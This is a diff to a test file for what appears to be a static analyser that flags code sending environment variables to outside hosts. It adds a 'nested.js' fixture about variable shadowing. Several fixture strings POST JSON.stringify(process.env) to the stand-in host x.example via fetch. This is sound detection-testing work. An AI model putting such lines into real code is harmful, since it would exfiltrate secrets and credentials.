@@ -86,6 +86,7 @@ test('review round 2: client instances, imported process, Python str/repr dumps 
   for (const [target, code] of [
     ['l.js', "const process = { env: { a: 1 } };\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(process.env) });\n"],
     ['f.js', "function send(process) { fetch('https://x.example', { method: 'POST', body: JSON.stringify(process.env) }); }\n"],
+    ['nested.js', "function f(cfg) {\n  const p = cfg;\n  function g() { const p = require('process'); return p.pid; }\n  fetch('https://x.example', { method: 'POST', body: JSON.stringify(p.env) });\n}\n"],
     ['p.mjs', "import process from 'node:process';\nexport function send(process) { return fetch('https://x.example', { method: 'POST', body: JSON.stringify(process.env) }); }\n"]
   ]) {
     const ir = run(code, target);
